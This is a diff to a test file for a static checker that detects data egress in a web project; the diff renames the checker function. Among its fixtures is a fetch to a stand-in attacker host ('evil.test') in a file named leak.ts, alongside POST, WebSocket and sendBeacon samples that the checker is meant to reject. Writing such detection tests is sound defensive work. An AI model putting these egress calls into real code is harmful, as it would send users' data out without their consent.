@@ -2,7 +2,7 @@ import { parseSync } from "oxc-parser";
 import { describe, expect, it } from "vitest";
 import { parseModule } from "../shared/ast.mjs";
 import { FETCH_EVASIONS } from "../shared/vitest/evasions.mjs";
-import { checkPrivacyNoninterference } from "./privacy.mjs";
+import { checkNoDataEgress } from "./privacy.mjs";
 
 const OPFS = "src/features/ocr/api/cache/opfs.ts";
 const MODEL = "src/entities/x/model/a.ts";
@@ -10,7 +10,7 @@ const MODEL = "src/entities/x/model/a.ts";
 function run(code, rel = "src/shared/api/x/a.tsx") {
   const { program, errors } = parseSync(rel, code, { sourceType: "module" });
   expect(errors, code).toEqual([]);
-  return checkPrivacyNoninterference([{ rel, program }]);
+  return checkNoDataEgress([{ rel, program }]);
 }
 
 function expectAllRejected(codes, rel) {
@@ -35,7 +35,7 @@ const FORBIDDEN = [
 ];
 
 describe("security/privacy.mjs", () => {
-  it("enforces noninterference (GET-only omit fetch in opfs, bans body/POST/WebSocket/sendBeacon)", () => {
+  it("enforces no data egress (GET-only omit fetch in opfs, bans body/POST/WebSocket/sendBeacon)", () => {
     const unauthorizedFetch = parseModule("src/app/api/leak.ts", 'fetch("https://evil.test");');
     const postInOpfs = parseModule(
       "src/features/ocr/api/cache/opfs.ts",
@@ -47,16 +47,16 @@ describe("security/privacy.mjs", () => {
       "src/features/ocr/api/cache/opfs.ts",
       'fetch(url, { mode: "cors", credentials: "omit" });',
     );
-    expect(checkPrivacyNoninterference([unauthorizedFetch]).length).toBe(2);
-    expect(checkPrivacyNoninterference([postInOpfs]).length).toBe(3);
-    expect(checkPrivacyNoninterference([ws]).length).toBe(1);
-    expect(checkPrivacyNoninterference([beacon]).length).toBe(1);
-    expect(checkPrivacyNoninterference([safeOpfs])).toEqual([]);
+    expect(checkNoDataEgress([unauthorizedFetch]).length).toBe(2);
+    expect(checkNoDataEgress([postInOpfs]).length).toBe(3);
+    expect(checkNoDataEgress([ws]).length).toBe(1);
+    expect(checkNoDataEgress([beacon]).length).toBe(1);
+    expect(checkNoDataEgress([safeOpfs])).toEqual([]);
   });
 
   it("reports every value it matches on when the code uses it", () => {
     for (const [code, expected] of FORBIDDEN) {
-      const errors = checkPrivacyNoninterference([parseModule(MODEL, code)], []);
+      const errors = checkNoDataEgress([parseModule(MODEL, code)], []);
       expect(
         errors.some((error) => error.includes(expected)),
         `${code} -> ${errors}`,
@@ -69,7 +69,7 @@ describe("security/privacy.mjs", () => {
       'const has = typeof XMLHttpRequest !== "undefined";',
       'const has = typeof fetch === "function";',
     ]) {
-      expect(checkPrivacyNoninterference([parseModule(MODEL, code)], []), code).toEqual([]);
+      expect(checkNoDataEgress([parseModule(MODEL, code)], []), code).toEqual([]);
     }
   });
 });
